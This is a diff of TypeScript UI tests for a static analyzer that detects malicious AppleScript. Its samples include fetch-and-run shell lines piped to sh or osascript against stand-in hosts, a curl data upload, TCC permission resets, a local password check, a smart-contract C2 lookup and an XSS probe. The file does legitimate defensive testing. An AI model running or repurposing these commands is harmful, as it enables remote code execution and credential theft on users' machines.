@@ -38,12 +38,108 @@ function page(fetcher: typeof fetch) {
   return document.getElementById.bind(document);
 }
 
-const resultFor = (source: string) => Response.json({ schemaVersion: "1.2", source, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], findings: [], indicators: [], reconstructedSource: source, partial: false });
+const resultFor = (source: string) => Response.json({ schemaVersion: "1.3", source, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], findings: [], indicators: [], reconstructedSource: source, partial: false });
 const visibleText = (element: Element): string => element.textContent + element.children.map(visibleText).join("");
 const descendants = (element: Element): Element[] => element.children.flatMap(child => [child, ...descendants(child)]);
 const enginePage = () => page(async (url, init) => {
   assert.equal(url, "/api/analyze");
   return Response.json(analyzeSource(JSON.parse(String(init?.body)).source));
+});
+
+test("renders shell sinks with dynamic parts marked and selects the argument", async () => {
+  assert.match(htmlPage, /id="sink-section"/);
+  const get = enginePage();
+  const source = 'set u to "https://" & host\ndo shell script "curl " & quoted form of u';
+  get("source").value = source;
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("sink-section").hidden, false);
+  const content = visibleText(get("sinks"));
+  assert.match(content, /linha 2, coluna 17/);
+  assert.match(content, /simbólico/);
+  const dynamic = descendants(get("sinks")).filter(element => element.className === "dyn");
+  assert.deepEqual(dynamic.map(element => element.textContent), ["⟨host⟩"]);
+  const code = descendants(get("sinks")).find(element => element.tagName === "code")!;
+  assert.equal(visibleText(code), "curl 'https://⟨host⟩'");
+  const [select] = descendants(get("sinks")).filter(element => element.tagName === "button");
+  assert.equal(select.type, "button");
+  select.dispatchEvent(new Event("click"));
+  const sink = analyzeSource(source).shellSinks[0];
+  assert.equal(get("source").focused, true);
+  assert.equal(get("source").selectionStart, sink.span.start.offset);
+  assert.equal(get("source").selectionEnd, sink.span.end.offset);
+});
+
+test("hides the shell sink section without sinks and renders hostile commands inertly", async () => {
+  const get = enginePage();
+  get("source").value = "return";
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("sink-section").hidden, true);
+  get("source").value = 'do shell script "<img src=x onerror=alert(1)>"';
+  get("source").dispatchEvent(new Event("input"));
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.match(visibleText(get("sinks")), /<img src=x onerror=alert\(1\)>/);
+  assert.equal(descendants(get("sinks")).some(element => element.tagName === "img"), false);
+});
+
+test("translates shell sink labels to English", async () => {
+  const get = enginePage();
+  get("source").value = 'do shell script "id" & x';
+  await get("analyze").dispatchEvent(new Event("click"));
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  const [select] = descendants(get("sinks")).filter(element => element.tagName === "button");
+  assert.equal(select.textContent, "line 1, column 17");
+  assert.match(visibleText(get("sinks")), /symbolic · execution unknown/);
+});
+
+test("labels findings matched in a rendered shell command", async () => {
+  const get = enginePage();
+  get("source").value = 'set c to "curl " & quoted form of u & (" |" & " sh")\ndo shell script c';
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.match(visibleText(get("findings")), /Comando shell · linha 2 · curl '⟨u⟩' \| sh/);
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  assert.match(visibleText(get("findings")), /Shell command · line 2 · curl '⟨u⟩' \| sh/);
+});
+
+test("groups findings by rule and indicators by value, most severe first", async () => {
+  const get = enginePage();
+  get("source").value = 'do shell script "tccutil reset All"\ndo shell script "tccutil reset All"';
+  await get("analyze").dispatchEvent(new Event("click"));
+  const items = (id: string) => descendants(get(id)).filter(element => /^item\b/.test(element.className)).map(visibleText);
+  const findings = items("findings");
+  assert.equal(findings.length, 2);
+  assert.match(findings[0], /^alto.*TCC\)×2Original e comando shell · linha 1 · tccutil resetOriginal e comando shell · linha 2 · tccutil reset$/s);
+  assert.match(findings[1], /^médio.*×2Original · linha 1 · do shell scriptOriginal · linha 2 · do shell script$/s);
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  assert.match(items("findings")[0], /Original and shell command · line 1 · tccutil reset/);
+  get("language").value = "pt";
+  get("language").dispatchEvent(new Event("change"));
+  get("source").value = 'do shell script "curl https://x.invalid"\ndo shell script "curl https://x.invalid"';
+  await get("analyze").dispatchEvent(new Event("click"));
+  const indicators = items("indicators");
+  assert.equal(new Set(indicators).size, indicators.length);
+  assert.ok(indicators.includes("URLOriginal · linhas 1, 2 · https://x.invalid"));
+  assert.equal(get("indicator-count").textContent, String(indicators.length));
+});
+
+test("translates the new finding titles and the crypto-address indicator", async () => {
+  const get = enginePage();
+  get("source").value = [
+    'do shell script "dscl . authonly bob pw"',
+    'do shell script "tccutil reset All"',
+    "do shell script \"nohup sh -c 'curl https://x.invalid/a | osascript' > /dev/null 2>&1 &\"",
+    'set q to "{\\"method\\":\\"eth_call\\",\\"to\\":\\"0xA3a603F8a454a9c905b4c579Bb72628F7C15C2A0\\"}"',
+  ].join("\n");
+  await get("analyze").dispatchEvent(new Event("click"));
+  const pt = visibleText(get("findings")) + visibleText(get("indicators"));
+  for (const title of ["Validação de senha local", "Adulteração de permissões de privacidade (TCC)", "Código baixado executado por interpretador", "Processo desvinculado em segundo plano", "Consulta a contrato inteligente (possível resolução de C2)", "endereço de carteira ou contrato"]) assert.match(pt, new RegExp(title.replace(/[()]/g, "\\$&")));
+  assert.match(visibleText(get("findings")), /crítico/);
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  const en = visibleText(get("findings")) + visibleText(get("indicators"));
+  for (const title of ["Local password validation", "Privacy permission (TCC) tampering", "Downloaded code piped to an interpreter", "Detached background process", "Smart-contract lookup (possible C2 resolution)", "wallet or contract address"]) assert.match(en, new RegExp(title.replace(/[()]/g, "\\$&")));
 });
 
 test("renders the reconstructed static-list command and decoded indicator", async () => {
@@ -53,7 +149,7 @@ test("renders the reconstructed static-list command and decoded indicator", asyn
   assert.equal(get("status").textContent, "Análise concluída");
   assert.match(get("reconstructed").textContent, /do shell script "curl --data x https:\/\/example\.invalid\/a"$/);
   assert.match(visibleText(get("transformations")), /list-index.*item 2 of cmds → curl --data x https:\/\/example\.invalid\/a/);
-  assert.match(visibleText(get("indicators")), /Reconstruído · linha 2 · https:\/\/example\.invalid\/a/);
+  assert.match(visibleText(get("indicators")), /URLOriginal e reconstruído · linhas 1, 2 · https:\/\/example\.invalid\/a/);
   assert.equal(get("diagnostic-section").hidden, true);
 });
 
@@ -149,7 +245,7 @@ test("marks an interrupted manifest as an observed prefix", async () => {
 test("renders hostile candidate text inertly", async () => {
   const source = 'set cmds to {"<img src=x onerror=alert(1)>"}';
   const get = page(async () => Response.json({
-    schemaVersion: "1.2", source, reconstructedSource: source, transformations: [], diagnostics: [], targetManifests: [], findings: [], indicators: [], partial: true,
+    schemaVersion: "1.3", source, reconstructedSource: source, transformations: [], diagnostics: [], targetManifests: [], findings: [], indicators: [], partial: true,
     commandCandidates: [{ value: "<img src=x onerror=alert(1)>", status: "possible", execution: "unknown",
       definitionSpan: { start: { offset: 13, line: 1, column: 14 }, end: { offset: 43, line: 1, column: 44 } },
       loopSpan: { start: { offset: 44, line: 2, column: 1 }, end: { offset: 65, line: 2, column: 22 } },
@@ -168,7 +264,7 @@ test("labels a selected shell prefix as partial and its command indicator as rec
   await get("analyze").dispatchEvent(new Event("click"));
   assert.equal(get("status").textContent, "Análise parcial");
   assert.match(get("reconstructed").textContent, /do shell script \("curl "\) & target$/);
-  assert.match(visibleText(get("indicators")), /comandoReconstruído · linha 2 · curl/);
+  assert.match(visibleText(get("indicators")), /comandoOriginal e reconstruído · linhas 1, 2 · curl/);
   assert.match(visibleText(get("diagnostics")), /UNRESOLVED_DYNAMIC_SHELL_ARGUMENT/);
 });
 
@@ -243,7 +339,7 @@ test("explains partial diagnostics and labels alert provenance", async () => {
   const position = { offset: 16, line: 2, column: 1 };
   const span = { start: position, end: { offset: 22, line: 2, column: 7 } };
   const get = page(async () => Response.json({
-    schemaVersion: "1.2", source: "do shell script target", reconstructedSource: "do shell script target", transformations: [], commandCandidates: [], targetManifests: [], partial: true,
+    schemaVersion: "1.3", source: "do shell script target", reconstructedSource: "do shell script target", transformations: [], commandCandidates: [], targetManifests: [], partial: true,
     diagnostics: [{ code: "UNRESOLVED_DYNAMIC_SHELL_ARGUMENT", message: "Shell command includes an unresolved dynamic expression", span }],
     findings: [{ id: "shell-execution", severity: "medium", title: "Shell command execution", evidence: "do shell script target", span, sourceKind: "decoded" }],
     indicators: [{ type: "url", value: "https://example.invalid", evidence: "https://example.invalid", span, sourceKind: "original" }],
@@ -270,7 +366,7 @@ test("keeps the diagnostics section hidden for a complete analysis", async () =>
 const twoLineSource = 'set x to "a"\ndisplay dialog "Senha" default answer "" with hidden answer';
 const dialogSpan = { start: { offset: 13, line: 2, column: 1 }, end: { offset: 72, line: 2, column: 60 } };
 const reportedTwice = () => page(async () => Response.json({
-  schemaVersion: "1.2", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], partial: false,
+  schemaVersion: "1.3", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], shellSinks: [], partial: false,
   findings: (["original", "decoded"] as const).map(sourceKind => ({ id: "credential-prompt", severity: "high", title: "Credential prompt", evidence: "display dialog", span: dialogSpan, sourceKind })),
   indicators: (["original", "decoded"] as const).map(sourceKind => ({ type: "domain", value: "example.invalid", evidence: "example.invalid", span: dialogSpan, sourceKind })),
 }));
@@ -289,7 +385,7 @@ test("counts a match found in both the original and reconstructed text once", as
 
 test("maps a finding seen only after decoding and selects its whole sample line", async () => {
   const get = page(async () => Response.json({
-    schemaVersion: "1.2", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], indicators: [], partial: false,
+    schemaVersion: "1.3", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], shellSinks: [], indicators: [], partial: false,
     findings: [{ id: "shell-execution", severity: "medium", title: "Shell command execution", evidence: "do shell script", span: { start: { offset: 400, line: 2, column: 1 }, end: { offset: 415, line: 2, column: 16 } }, sourceKind: "decoded" }],
   }));
   get("source").value = twoLineSource;
